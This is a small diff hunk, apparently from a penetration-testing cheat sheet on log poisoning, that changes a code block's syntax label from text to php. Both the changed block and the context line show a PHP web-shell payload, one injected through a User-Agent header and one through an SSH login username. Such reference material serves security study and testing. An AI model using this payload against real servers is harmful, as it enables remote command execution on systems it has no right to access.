@@ -352,7 +352,7 @@ User-Agent: <?php system($_GET['cmd']); ?>
 {% endcode %}
 
 {% code title="Inject into SSH auth log via username" overflow="wrap" %}
-```text
+```php
 <?php system($_GET['cmd']); ?>
 ```
 {% endcode %}
